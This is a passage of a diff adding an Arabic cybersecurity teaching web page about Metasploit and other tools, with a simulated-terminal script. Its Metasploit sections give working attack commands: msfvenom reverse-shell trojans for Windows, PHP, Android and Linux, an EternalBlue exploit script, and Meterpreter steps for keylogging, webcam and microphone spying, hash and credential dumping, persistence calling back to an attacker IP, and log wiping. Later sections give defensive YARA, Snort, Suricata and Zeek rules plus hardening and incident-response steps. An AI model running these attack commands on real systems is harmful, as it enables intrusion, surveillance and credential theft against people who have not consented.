+meterpreter > ps               <span class="code-comment"># عرض جميع العمليات</span><br>
+meterpreter > getpid           <span class="code-comment"># معرف عملية Meterpreter</span><br>
+<br>
+<span class="code-comment"># === التنقل والملفات ===</span><br>
+meterpreter > pwd              <span class="code-comment"># المسار الحالي</span><br>
+meterpreter > ls               <span class="code-comment"># عرض الملفات</span><br>
+meterpreter > cd C:\\          <span class="code-comment"># تغيير المجلد</span><br>
+meterpreter > download secret.txt  <span class="code-comment"># تنزيل ملف</span><br>
+meterpreter > upload backdoor.exe  <span class="code-comment"># رفع ملف</span><br>
+meterpreter > edit file.txt    <span class="code-comment"># تعديل ملف</span><br>
+meterpreter > cat file.txt     <span class="code-comment"># عرض محتوى ملف</span><br>
+<br>
+<span class="code-comment"># === التصعيد والتحكم ===</span><br>
+meterpreter > getsystem        <span class="code-comment"># محاولة الحصول على SYSTEM</span><br>
+meterpreter > migrate 1234     <span class="code-comment"># الانتقال إلى عملية أخرى</span><br>
+meterpreter > kill 5678        <span class="code-comment"># إنهاء عملية</span><br>
+meterpreter > execute -f cmd.exe -i  <span class="code-comment"># تنفيذ أمر</span><br>
+<br>
+<span class="code-comment"># === التجسس ===</span><br>
+meterpreter > screenshot       <span class="code-comment"># لقطة شاشة</span><br>
+meterpreter > webcam_list      <span class="code-comment"># عرض الكاميرات</span><br>
+meterpreter > webcam_snap      <span class="code-comment"># التقاط صورة من الكاميرا</span><br>
+meterpreter > record_mic       <span class="code-comment"># تسجيل الميكروفون</span><br>
+meterpreter > keyscan_start    <span class="code-comment"># بدء تسجيل ضغطات المفاتيح</span><br>
+meterpreter > keyscan_dump     <span class="code-comment"># عرض ما تم تسجيله</span><br>
+meterpreter > keyscan_stop     <span class="code-comment"># إيقاف التسجيل</span><br>
+<br>
+<span class="code-comment"># === جمع المعلومات ===</span><br>
+meterpreter > hashdump         <span class="code-comment"># استخراج التجزئات (Hashes)</span><br>
+meterpreter > run post/windows/gather/credentials  <span class="code-comment"># جمع بيانات الاعتماد</span><br>
+meterpreter > run post/windows/gather/enum_logged_on_users  <span class="code-comment"># المستخدمون المسجلون</span><br>
+<br>
+<span class="code-comment"># === الثبات (Persistence) ===</span><br>
+meterpreter > run persistence -X -i 30 -p 4444 -r 192.168.1.50<br>
+<span class="code-comment"># -X: التشغيل عند بدء النظام</span><br>
+<span class="code-comment"># -i: فاصل الاتصال (ثواني)</span><br>
+<span class="code-comment"># -p: المنفذ</span><br>
+<span class="code-comment"># -r: عنوان IP المهاجم</span><br>
+<br>
+<span class="code-comment"># === التنقل الشبكي ===</span><br>
+meterpreter > ipconfig         <span class="code-comment"># معلومات الشبكة</span><br>
+meterpreter > route            <span class="code-comment"># جدول التوجيه</span><br>
+meterpreter > portfwd add -l 3389 -p 3389 -r 192.168.2.100  <span class="code-comment"># توجيه منافذ</span><br>
+<br>
+<span class="code-comment"># === إخفاء الأدلة ===</span><br>
+meterpreter > clearev          <span class="code-comment"># مسح سجلات النظام</span><br>
+meterpreter > timestomp file.txt -f  <span class="code-comment"># تغيير أوقات الملف</span><br>
+<br>
+<span class="code-comment"># === الخروج ===</span><br>
+meterpreter > exit             <span class="code-comment"># الخروج من Meterpreter</span><br>
+meterpreter > background       <span class="code-comment"># وضع الجلسة في الخلفية</span><br>
+<br>
+<span class="code-comment"># إدارة الجلسات:</span><br>
+msf6 > sessions               <span class="code-comment"># عرض جميع الجلسات</span><br>
+msf6 > sessions -i 1          <span class="code-comment"># العودة إلى جلسة 1</span><br>
+msf6 > sessions -k 1          <span class="code-comment"># إنهاء جلسة 1</span>
+                        </div>
+
+                        <div id="msf-advanced" class="code-block">
+<span class="code-comment"># ============ Metasploit المتقدم ============</span><br>
+<br>
+<span class="code-comment"># === msfvenom لإنشاء حملات مخصصة ===</span><br>
+<span class="code-comment"># إنشاء حملة exe:</span><br>
+$ msfvenom -p windows/meterpreter/reverse_tcp \<br>
+LHOST=192.168.1.50 LPORT=4444 \<br>
+-f exe -o trojan.exe<br>
+<br>
+<span class="code-comment"># إنشاء حملة مع تشفير:</span><br>
+$ msfvenom -p windows/meterpreter/reverse_tcp \<br>
+LHOST=192.168.1.50 LPORT=4444 \<br>
+-e x86/shikata_ga_nai -i 5 \<br>
+-f exe -o encrypted_trojan.exe<br>
+<br>
+<span class="code-comment"># إنشاء حملة PHP:</span><br>
+$ msfvenom -p php/meterpreter_reverse_tcp \<br>
+LHOST=192.168.1.50 LPORT=4444 \<br>
+-f raw -o shell.php<br>
+<br>
+<span class="code-comment"># إنشاء حملة Android:</span><br>
+$ msfvenom -p android/meterpreter/reverse_tcp \<br>
+LHOST=192.168.1.50 LPORT=4444 \<br>
+-o android_app.apk<br>
+<br>
+<span class="code-comment"># إنشاء حملة Linux:</span><br>
+$ msfvenom -p linux/x86/meterpreter/reverse_tcp \<br>
+LHOST=192.168.1.50 LPORT=4444 \<br>
+-f elf -o backdoor.elf<br>
+<br>
+<span class="code-comment"># === تشغيل Listener ===</span><br>
+msf6 > use exploit/multi/handler<br>
+msf6 exploit(multi/handler) > set PAYLOAD windows/meterpreter/reverse_tcp<br>
+msf6 exploit(multi/handler) > set LHOST 192.168.1.50<br>
+msf6 exploit(multi/handler) > set LPORT 4444<br>
+msf6 exploit(multi/handler) > set ExitOnSession false<br>
+msf6 exploit(multi/handler) > exploit -j<br>
+<br>
+<span class="code-comment"># === استخدام Resource Scripts ===</span><br>
+<span class="code-comment"># إنشاء ملف script.rc:</span><br>
+use exploit/windows/smb/ms17_010_eternalblue<br>
+set RHOSTS 192.168.1.100<br>
+set LHOST 192.168.1.50<br>
+set LPORT 4444<br>
+set PAYLOAD windows/x64/meterpreter/reverse_tcp<br>
+exploit<br>
+<br>
+<span class="code-comment"># تشغيل الـ script:</span><br>
+$ msfconsole -r script.rc<br>
+<br>
+<span class="code-comment"># === قاعدة البيانات ===</span><br>
+$ msfdb init                <span class="code-comment"># تهيئة قاعدة البيانات</span><br>
+$ msfdb start               <span class="code-comment"># بدء قاعدة البيانات</span><br>
+<br>
+<span class="code-comment"># داخل msfconsole:</span><br>
+msf6 > db_status            <span class="code-comment"># حالة قاعدة البيانات</span><br>
+msf6 > hosts                <span class="code-comment"># عرض المضيفين</span><br>
+msf6 > services             <span class="code-comment"># عرض الخدمات</span><br>
+msf6 > loot                 <span class="code-comment"># عرض الغنائم</span><br>
+msf6 > creds                <span class="code-comment"># عرض بيانات الاعتماد</span><br>
+<br>
+<span class="code-comment"># === المسح التلقائي ===</span><br>
+msf6 > db_nmap -sV 192.168.1.0/24<br>
+msf6 > services -p 445 -R<br>
+msf6 > hosts -c address,os_name<br>
+<br>
+<span class="code-comment"># === تطوير وحدات مخصصة ===</span><br>
+<span class="code-comment"># نموذج لوحدة استغلال بسيطة:</span><br>
+require 'msf/core'<br>
+<br>
+class MetasploitModule < Msf::Exploit::Remote<br>
+    Rank = NormalRanking<br>
+    <br>
+    def initialize(info = {})<br>
+        super(update_info(info,<br>
+            'Name'           => 'Sample Exploit',<br>
+            'Description'    => %q{ This is a sample exploit },<br>
+            'Author'         => [ 'Your Name' ],<br>
+            'License'        => MSF_LICENSE,<br>
+            'References'     => [<br>
+                [ 'CVE', '2023-12345' ]<br>
+            ]<br>
+        ))<br>
+    end<br>
+    <br>
+    def exploit<br>
+        <span class="code-comment"># كود الاستغلال هنا</span><br>
+        print_status("Exploiting...")<br>
+    end<br>
+end
+                        </div>
+                    </div>
+
+                    <div class="protection-section">
+                        <h3 class="section-title" style="color: var(--secondary);">
+                            <i class="fas fa-shield-alt"></i>
+                            🛡️ كيفية الحماية من Metasploit - استراتيجيات متكاملة 🛡️
+                        </h3>
+                        
+                        <div class="protection-grid">
+                            <div class="protection-card danger">
+                                <h4><i class="fas fa-syringe" style="color: var(--danger);"></i> 1. منع الثغرات والاستغلال</h4>
+                                <p><strong>إصلاح الأنظمة والبرامج:</strong></p>
+                                <div class="code-block" style="font-size: 0.95rem; margin: 15px 0;">
+<span class="code-comment"># === تحديث الأنظمة ===</span><br>
+<span class="code-comment"># على Windows (PowerShell):</span><br>
+> Install-Module -Name PSWindowsUpdate<br>
+> Get-WindowsUpdate -Install -AcceptAll -AutoReboot<br>
+<br>
+<span class="code-comment"># على Linux (Debian/Ubuntu):</span><br>
+$ sudo apt update && sudo apt upgrade -y<br>
+$ sudo unattended-upgrade -d<br>
+<br>
+<span class="code-comment"># على Linux (RHEL/CentOS):</span><br>
+$ sudo yum update -y<br>
+$ sudo yum install yum-cron<br>
+$ sudo systemctl enable yum-cron<br>
+<br>
+<span class="code-comment"># === حماية الذاكرة ===</span><br>
+<span class="code-comment"># تفعيل DEP (Data Execution Prevention):</span><br>
+<span class="code-comment"># Windows: System Properties → Advanced → Performance Settings → Data Execution Prevention</span><br>
+<br>
+<span class="code-comment"># على Windows (CMD):</span><br>
+> bcdedit /set {current} nx AlwaysOn<br>
+<br>
+<span class="code-comment"># تفعيل ASLR (Address Space Layout Randomization):</span><br>
+<span class="code-comment"># على Linux:</span><br>
+$ echo 2 > /proc/sys/kernel/randomize_va_space<br>
+<br>
+<span class="code-comment"># لجعل التغيير دائم:</span><br>
+$ echo "kernel.randomize_va_space = 2" >> /etc/sysctl.conf<br>
+$ sysctl -p<br>
+<br>
+<span class="code-comment"># تفعيل Stack Canaries:</span><br>
+<span class="code-comment"># عند التجميع مع GCC:</span><br>
+$ gcc -fstack-protector-all -o program program.c<br>
+<br>
+<span class="code-comment"># === برامج مكافحة الفيروسات ===</span><br>
+<span class="code-comment"># ClamAV على Linux:</span><br>
+$ sudo apt install clamav clamav-daemon<br>
+$ sudo freshclam  <span class="code-comment"># تحديث قواعد الفيروسات</span><br>
+$ clamscan -r /home  <span class="code-comment"># فحص مجلد /home</span><br>
+<br>
+<span class="code-comment"># تفعيل Windows Defender:</span><br>
+> Set-MpPreference -DisableRealtimeMonitoring $false<br>
+> Set-MpPreference -DisableBehaviorMonitoring $false<br>
+> Set-MpPreference -DisableIOAVProtection $false
+                                </div>
+                            </div>
+
+                            <div class="protection-card">
+                                <h4><i class="fas fa-virus-slash" style="color: var(--primary);"></i> 2. اكتشاف Meterpreter والبرمجيات الخبيثة</h4>
+                                <p><strong>أدوات الاكتشاف والتحليل:</strong></p>
+                                <div class="code-block" style="font-size: 0.95rem; margin: 15px 0;">
+<span class="code-comment"># === YARA لاكتشاف Meterpreter ===</span><br>
+<span class="code-comment"># قاعدة YARA لاكتشاف Meterpreter:</span><br>
+rule Meterpreter_Detection {<br>
+    meta:<br>
+        description = "Detects Meterpreter payload"<br>
+        author = "Security Team"<br>
+        date = "2023-10-05"<br>
+    strings:<br>
+        $a = "meterpreter" nocase<br>
+        $b = "reverse_tcp"<br>
+        $c = "metsrv.dll"<br>
+        $d = "stdapi"<br>
+        $e = "core"<br>
+    condition:<br>
+        3 of them<br>
+}<br>
+<br>
+<span class="code-comment"># استخدام YARA:</span><br>
+$ yara -r meterpreter.yar /var/www/html<br>
+<br>
+<span class="code-comment"># === Volatility لتحليل الذاكرة ===</span><br>
+<span class="code-comment"># تحليل عمليات Meterpreter:</span><br>
+$ volatility -f memory.dump --profile=Win7SP1x64 pslist<br>
+$ volatility -f memory.dump --profile=Win7SP1x64 malfind<br>
+$ volatility -f memory.dump --profile=Win7SP1x64 ldrmodules<br>
+<br>
+<span class="code-comment"># === Sysinternals على Windows ===</span><br>
+<span class="code-comment"># Process Explorer:</span><br>
+<span class="code-comment"># تحميل من: https://docs.microsoft.com/en-us/sysinternals/</span><br>
+<span class="code-comment"># البحث عن عمليات مشبوهة:</span><br>
+<span class="code-comment"># - عمليات مخفية</span><br>
+<span class="code-comment"># - عمليات بدون وصف</span><br>
+<span class="code-comment"># - اتصالات شبكية غير عادية</span><br>
+<br>
+<span class="code-comment"># === PowerShell للكشف ===</span><br>
+<span class="code-comment"># البحث عن عمليات Meterpreter:</span><br>
+> Get-Process | Where-Object {$_.ProcessName -match "metsrv|migrate"}<br>
+<br>
+<span class="code-comment"># البحث عن اتصالات غير عادية:</span><br>
+> Get-NetTCPConnection | Where-Object {$_.RemotePort -eq 4444}<br>
+<br>
+<span class="code-comment"># فحص الملفات المشبوهة:</span><br>
+> Get-ChildItem -Path C:\ -Include *.exe -Recurse -ErrorAction SilentlyContinue |<br>
+  Where-Object {$_.Length -gt 1000000} | Select-Object FullName
+                                </div>
+                            </div>
+
+                            <div class="protection-card">
+                                <h4><i class="fas fa-network-wired" style="color: var(--warning);"></i> 3. مراقبة الشبكة والاتصالات</h4>
+                                <p><strong>اكتشاف الاتصالات المشبوهة:</strong></p>
+                                <div class="code-block" style="font-size: 0.95rem; margin: 15px 0;">
+<span class="code-comment"># === قواعد Snort/Suricata ===</span><br>
+<span class="code-comment"># اكتشاف اتصالات Meterpreter:</span><br>
+alert tcp any any -> any 4444 <br>
+(msg:"Possible Meterpreter Connection"; <br>
+flow:to_server,established; <br>
+content:"|00 00 00 10|"; depth:4; offset:0; <br>
+classtype:trojan-activity; sid:1000002; rev:1;)<br>
+<br>
+<span class="code-comment"># اكتشاف استغلال EternalBlue:</span><br>
+alert tcp any any -> any 445 <br>
+(msg:"ET EXPLOIT Possible EternalBlue SMB Echo Response"; <br>
+flow:established,to_client; <br>
+content:"|FF|SMB|73 00 00 00 00|"; depth:8; offset:4; <br>
+classtype:attempted-admin; sid:2024218; rev:2;)<br>
+<br>
+<span class="code-comment"># === Zeek (Bro) IDS ===</span><br>
+<span class="code-comment"># سكربت Zeek لاكتشاف Meterpreter:</span><br>
+event connection_established(c: connection) {<br>
+    if (c$id$resp_p == 4444/tcp) {<br>
+        NOTICE([$note=ATTACK::Meterpreter,<br>
+                $msg="Possible Meterpreter connection",<br>
+                $conn=c]);<br>
+    }<br>
+}<br>
+<br>
+<span class="code-comment"># === اكتشاف الاتصالات العكسية ===</span><br>
+<span class="code-comment"># باستخدام tcpdump:</span><br>
+$ sudo tcpdump -i eth0 'tcp[13] & 2 != 0 and dst port 4444'<br>
+<br>
+<span class="code-comment"># باستخدام netstat:</span><br>
+$ netstat -tulpn | grep -E '(4444|5555|6666|7777|8888)'<br>
+<br>
+<span class="code-comment"># على Windows:</span><br>
+> netstat -ano | findstr ":4444"<br>
+<br>
+<span class="code-comment"># === اكتشاف DNS Tunneling ===</span><br>
+<span class="code-comment"># Metasploit يستخدم DNS Tunneling أحياناً:</span><br>
+$ sudo tcpdump -i eth0 -n 'udp port 53' | \<br>
+awk '{print $5}' | cut -d. -f1 | sort | uniq -c | sort -rn<br>
+<br>
+<span class="code-comment"># قاعدة Suricata لاكتشاف DNS Tunneling:</span><br>
+alert dns any any -> any any <br>
+(msg:"ET TROJAN DNS Tunnel Likely Request"; <br>
+dns.query; content:".onion"; nocase; <br>
+classtype:trojan-activity; sid:2028365; rev:1;)
+                                </div>
+                            </div>
+
+                            <div class="protection-card">
+                                <h4><i class="fas fa-user-shield" style="color: var(--secondary);"></i> 4. تقليل الصلاحيات والسياسات</h4>
+                                <p><strong>مبدأ الامتياز الأدنى:</strong></p>
+                                <div class="code-block" style="font-size: 0.95rem; margin: 15px 0;">
+<span class="code-comment"># === على Linux ===</span><br>
+<span class="code-comment"># استخدام AppArmor:</span><br>
+$ sudo apt install apparmor apparmor-profiles apparmor-utils<br>
+$ sudo aa-enforce /etc/apparmor.d/*<br>
+$ sudo aa-status<br>
+<br>
+<span class="code-comment"># إنشاء ملف تعريف AppArmor لخدمة:</span><br>
+$ sudo aa-genprof /usr/sbin/apache2<br>
+<br>
+<span class="code-comment"># استخدام SELinux (لـ RHEL/CentOS):</span><br>
+$ sudo setenforce 1<br>
+$ getenforce  <span class="code-comment"># يجب يرجع Enforcing</span><br>
+$ sudo semanage port -a -t http_port_t -p tcp 8080<br>
+<br>
+<span class="code-comment"># === على Windows ===</span><br>
+<span class="code-comment"># تفعيل UAC على أعلى مستوى:</span><br>
+<span class="code-comment"># Control Panel → User Accounts → Change User Account Control settings</span><br>
+<br>
+<span class="code-comment"># عبر PowerShell:</span><br>
+> Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" `<br>
+  -Name "ConsentPromptBehaviorAdmin" -Value 2<br>
+<br>
+<span class="code-comment"># استخدام حساب مستخدم عادي:</span><br>
+<span class="code-comment"># لا تستخدم حساب Administrator للعمل اليومي</span><br>
+<br>
+<span class="code-comment"># === سياسات المجموعة (Group Policy) ===</span><br>
+<span class="code-comment"># gpedit.msc → Computer Configuration → Windows Settings → Security Settings</span><br>
+<span class="code-comment"># 1. Account Policies → Password Policy</span><br>
+<span class="code-comment"># 2. Local Policies → User Rights Assignment</span><br>
+<span class="code-comment"># 3. Local Policies → Security Options</span><br>
+<br>
+<span class="code-comment"># عبر PowerShell:</span><br>
+> secedit /export /cfg C:\secpol.cfg<br>
+<span class="code-comment"># تعديل الملف ثم:</span><br>
+> secedit /configure /db C:\Windows\security\local.sdb /cfg C:\secpol.cfg<br>
+<br>
+<span class="code-comment"># === التحكم في تنفيذ البرامج ===</span><br>
+<span class="code-comment"># AppLocker على Windows:</span><br>
+<span class="code-comment"># gpedit.msc → Computer Configuration → Windows Settings → Security Settings → Application Control Policies → AppLocker</span><br>
+<br>
+<span class="code-comment"># عبر PowerShell:</span><br>
+> New-AppLockerPolicy -RuleType Publisher,Hash,Path -User Everyone `<br>
+  -RuleName "Allow Windows" -XML -FilePath "C:\Policy.xml"
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="protection-card" style="margin-top: 30px; background: rgba(30, 41, 59, 0.9); border-left: 6px solid var(--danger);">
+                            <h4><i class="fas fa-exclamation-triangle" style="color: var(--danger);"></i> خطة طوارئ عند اكتشاف اختراق Metasploit</h4>
+                            <div class="step-by-step">
+                                <div class="step">
+                                    <strong>🔴 المرحلة 1: العزل الفوري</strong><br>
+                                    1. فصل الجهاز المخترق عن الشبكة فورياً<br>
+                                    2. تغيير جميع كلمات المرور (خاصة Domain Admin)<br>
+                                    3. إغلاق حسابات المستخدمين المشتبه بهم<br>
+                                    4. مراجعة قواعد جدران الحماية
+                                </div>
+                                <div class="step">
+                                    <strong>🟡 المرحلة 2: التحليل والتقييم</strong><br>
+                                    1. أخذ صورة للذاكرة (Memory dump)<br>
+                                    2. جمع السجلات والشواهد (Logs & Evidence)<br>
+                                    3. تحليل طريقة الاختراق ونقطة الدخول<br>
+                                    4. تحديد مدى الضرر والبيانات المسربة
+                                </div>
+                                <div class="step">
+                                    <strong>🟢 المرحلة 3: الاستعادة والعلاج</strong><br>
+                                    1. تنظيف النظام من البرمجيات الخبيثة<br>
+                                    2. تثبيت التحديثات الأمنية العاجلة<br>
+                                    3. إعادة بناء الأنظمة المتضررة<br>
+                                    4. تنفيذ إجراءات الحماية الإضافية
+                                </div>
+                                <div class="step">
+                                    <strong>🔵 المرحلة 4: الوقاية المستقبلية</strong><br>
+                                    1. مراجعة سياسات الأمن وتحديثها<br>
+                                    2. تدريب المستخدمين على التوعية الأمنية<br>
+                                    3. تنفيذ أنظمة مراقبة وتحذير مبكر<br>
+                                    4. إجراء اختبارات اختراق دورية
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="interactive-tools">
+                        <h3 class="section-title">
+                            <i class="fas fa-viruses"></i>
+                            مختبر Metasploit التفاعلي
+                        </h3>
+                        <div class="tool-buttons">
+                            <button class="interactive-btn" onclick="runExperiment('msf-eternalblue')">
+                                <i class="fas fa-skull-crossbones"></i>
+                                محاكاة استغلال EternalBlue
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('msf-meterpreter')">
+                                <i class="fas fa-terminal"></i>
+                                تجربة أوامر Meterpreter
+                            </button>
+                            <button class="interactive-btn danger" onclick="runExperiment('detect-meterpreter')">
+                                <i class="fas fa-search"></i>
+                                اكتشاف Meterpreter
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('block-reverse-shell')">
+                                <i class="fas fa-shield-virus"></i>
+                                حظر Reverse Shells
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('harden-windows')">
+                                <i class="fas fa-laptop-code"></i>
+                                تأمين Windows ضد Metasploit
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('incident-response')">
+                                <i class="fas fa-ambulance"></i>
+                                محاكاة الاستجابة للحادث
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Hydra -->
+                <div id="hydra-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🔑 ما هي أداة Hydra؟</h3>
+                            <p>Hydra هي أداة هجوم قوة (Brute Force) سريعة ومرنة تدعم العديد من البروتوكولات للهجوم على خدمات المصادقة. تم تطويرها بواسطة van Hauser من فريق THC (The Hacker's Choice).</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم SQLMap -->
+                <div id="sqlmap-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>💉 ما هي أداة SQLMap؟</h3>
+                            <p>SQLMap هي أداة اختبار اختراق مفتوحة المصدر تعمل على أتمتة عملية اكتشاف واستغلال ثغرات حقن SQL (SQL Injection) وأخذ قواعد البيانات.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Wireshark -->
+                <div id="wireshark-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>📡 ما هي أداة Wireshark؟</h3>
+                            <p>Wireshark هي أداة تحليل بروتوكولات الشبكات مفتوحة المصدر، تستخدم لتصحيح الأخطاء في الشبكة وتحليل البروتوكولات وتطوير البرمجيات والتعليم.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم WHOIS -->
+                <div id="whois-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🌐 ما هي أداة WHOIS؟</h3>
+                            <p>WHOIS هي خدمة استعلام عن قواعد البيانات توفر معلومات حول النطاقات (Domains) وعناوين IP والأشخاص أو المنظمات المسجلة.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم John -->
+                <div id="john-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🔓 ما هي أداة John the Ripper؟</h3>
+                            <p>John the Ripper هي أداة لكسر كلمات المرور، مصممة لاكتشاف كلمات المرور الضعيفة في أنظمة Unix، Windows، وأي نظام آخر.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Hashcat -->
+                <div id="hashcat-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>⚡ ما هي أداة Hashcat؟</h3>
+                            <p>Hashcat هي أداة استعادة كلمة المرور الأسرع والأكثر تقدماً، تدعم خمسة أوضاع هجوم مختلفة لأكثر من 300 خوارزمية تجزئة.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Maltego -->
+                <div id="maltego-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🕸️ ما هي أداة Maltego؟</h3>
+                            <p>Maltego هي أداة للاستخبارات المصدر المفتوح وجمع المعلومات، تستخدم لتحليل العلاقات بين الأشخاص والمنظمات والنطاقات وعناوين IP.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Snort -->
+                <div id="snort-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🚨 ما هي أداة Snort؟</h3>
+                            <p>Snort هو نظام كشف التسلل مفتوح المصدر (IDS) ونظام منع التسلل (IPS) قادر على تحليل حركة المرور في الوقت الحقيقي وتنفيذ البحث عن التوقيعات.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Fail2ban -->
+                <div id="fail2ban-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>⛔ ما هي أداة Fail2ban؟</h3>
+                            <p>Fail2ban هي أداة لمنع اختراق الخوادم عن طريق مراقبة سجلات النظام بحثاً عن أنماط ضارة وحظر عناوين IP المؤذية مؤقتاً.</p>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Nessus -->
+                <div id="nessus-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🔍 ما هي أداة Nessus؟</h3>
+                            <p>Nessus هو ماسح ضوئي للثغرات يساعد في تحديد نقاط الضعف والتكوينات الخاطئة والبرامج الضارة على مجموعة متنوعة من الأنظمة.</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </main>
+
+        <!-- الطرفية التفاعلية -->
+        <aside class="terminal-panel">
+            <div class="terminal-header">
+                <div class="terminal-title">
+                    <i class="fas fa-terminal"></i>
+                    Terminal v2.1 - مختبر الحماية
+                </div>
+                <div class="terminal-controls">
+                    <div class="terminal-btn close" onclick="clearTerminal()"></div>
+                    <div class="terminal-btn minimize"></div>
+                    <div class="terminal-btn maximize"></div>
+                </div>
+            </div>
+            <div class="terminal-body" id="terminalOutput">
+                <!-- سيتم ملؤه بالكود -->
+            </div>
+        </aside>
+    </div>
+
+    <script>
+        // ===== تهيئة النظام =====
+        console.log('🚀 بدء تشغيل مختبر الحماية الشامل...');
+        
+        let currentTool = 'nmap';
+        let terminalLineIndex = 0;
+        let terminalHistory = [];
+        let isTerminalAnimating = false;
+
+        // ===== إدارة الأدوات =====
+        document.querySelectorAll('.tool-item').forEach(item => {
+            item.addEventListener('click', function() {
+                const toolId = this.dataset.tool;
+                
+                // إزالة النشاط من جميع الأدوات
+                document.querySelectorAll('.tool-item').forEach(i => {
+                    i.classList.remove('active');
+                });
+                
+                // إضافة النشاط للعنصر المحدد
+                this.classList.add('active');
+                
+                // إخفاء جميع الأقسام
+                document.querySelectorAll('.tool-section').forEach(section => {
+                    section.classList.remove('active');
+                });
+                
+                // إظهار قسم الأداة المحددة
+                const toolSection = document.getElementById(`${toolId}-section`);
+                if (toolSection) {
+                    toolSection.classList.add('active');
+                    currentTool = toolId;
+                    
+                    // تحديث العناوين
+                    updateToolTitle(toolId);
+                    
+                    // تحديث الطرفية
+                    updateTerminalForTool(toolId);
+                    
+                    // تسجيل النشاط
+                    console.log(`✅ تم التبديل إلى: ${toolId}`);
+                }
+            });
+        });
+
+        // ===== تحديث العناوين =====
+        function updateToolTitle(toolId) {
+            const titles = {
+                'nmap': {
+                    title: 'Nmap - Network Mapper',
+                    subtitle: 'أداة مسح الشبكات الأكثر شهرة - فهمها لحماية شبكتك'
+                },
+                'metasploit': {
+                    title: 'Metasploit Framework',
+                    subtitle: 'إطار الاستغلال الأقوى في العالم - تعلم كيف يعمل لتقوية دفاعاتك'
+                },
+                'hydra': {
+                    title: 'Hydra - Brute Force Tool',
+                    subtitle: 'هجوم القوة على كلمات المرور - كيف تحمي حساباتك'
+                },
+                'sqlmap': {
+                    title: 'SQLMap - SQL Injection',
+                    subtitle: 'اكتشاف واستغلال ثغرات SQL - حماية قواعد البيانات'
+                },
+                'wireshark': {
+                    title: 'Wireshark - Network Analyzer',
+                    subtitle: 'تحليل حركة مرور الشبكة - فهم الاتصالات المشبوهة'
+                },
+                'whois': {
+                    title: 'WHOIS - Domain Lookup',
+                    subtitle: 'جمع معلومات النطاقات - الحماية من الاستطلاع'
+                },
+                'john': {
+                    title: 'John the Ripper',
+                    subtitle: 'كسر كلمات المرور - بناء كلمات مرور قوية'
+                },
+                'hashcat': {
+                    title: 'Hashcat - Password Recovery',
+                    subtitle: 'أسرع أداة لكسر التجزئات - فهم خوارزميات التجزئة'
+                },
+                'maltego': {
+                    title: 'Maltego - OSINT Tool',
+                    subtitle: 'جمع المعلومات من مصادر مفتوحة - حماية خصوصيتك'
+                },
+                'snort': {
+                    title: 'Snort - IDS/IPS',
+                    subtitle: 'كشف ومنع التسلل - خط الدفاع الأول'
+                },
+                'fail2ban': {
+                    title: 'Fail2ban - Intrusion Prevention',
+                    subtitle: 'حظر IPs خبيثة - حماية الخوادم من الهجمات'
+                },
+                'nessus': {
+                    title: 'Nessus - Vulnerability Scanner',
+                    subtitle: 'فحص الثغرات الأمنية - البقاء محدثاً وآمناً'
+                }
+            };
+            
+            if (titles[toolId]) {
+                document.getElementById('toolTitle').textContent = titles[toolId].title;
+                document.getElementById('toolSubtitle').textContent = titles[toolId].subtitle;
+            }
+        }
+
+        // ===== إدارة تبويبات الكود =====
+        document.querySelectorAll('.code-tab').forEach(tab => {
+            tab.addEventListener('click', function() {
+                const tabId = this.dataset.tab;
+                const parent = this.closest('.code-examples');
+                
+                // تحديث التبويب النشط
+                parent.querySelectorAll('.code-tab').forEach(t => {
+                    t.classList.remove('active');
+                });
+                this.classList.add('active');
+                
+                // إخفاء جميع كتل الكود
+                parent.querySelectorAll('.code-block').forEach(block => {
+                    block.classList.remove('active-tab');
+                });
+                
+                // إظهار كتلة الكود المناسبة
+                const targetBlock = document.getElementById(tabId);
+                if (targetBlock) {
+                    targetBlock.classList.add('active-tab');
+                }
+            });
+        });
+
+        // ===== الطرفية التفاعلية =====
+        function initTerminal() {
+            const terminal = document.getElementById('terminalOutput');
+            terminal.innerHTML = '';
+            terminalLineIndex = 0;
+            
+            const welcomeMessage = [
+                {text: "██╗  ██╗███████╗██╗   ██╗██╗███╗   ██╗██╗████████╗██╗   ██╗", type: "output", delay: 50},
+                {text: "██║ ██╔╝██╔════╝██║   ██║██║████╗  ██║██║╚══██╔══╝╚██╗ ██╔╝", type: "output", delay: 50},
+                {text: "█████╔╝ █████╗  ██║   ██║██║██╔██╗ ██║██║   ██║    ╚████╔╝ ", type: "output", delay: 50},
+                {text: "██╔═██╗ ██╔══╝  ╚██╗ ██╔╝██║██║╚██╗██║██║   ██║     ╚██╔╝  ", type: "output", delay: 50},
+                {text: "██║  ██╗███████╗ ╚████╔╝ ██║██║ ╚████║██║   ██║      ██║   ", type: "output", delay: 50},
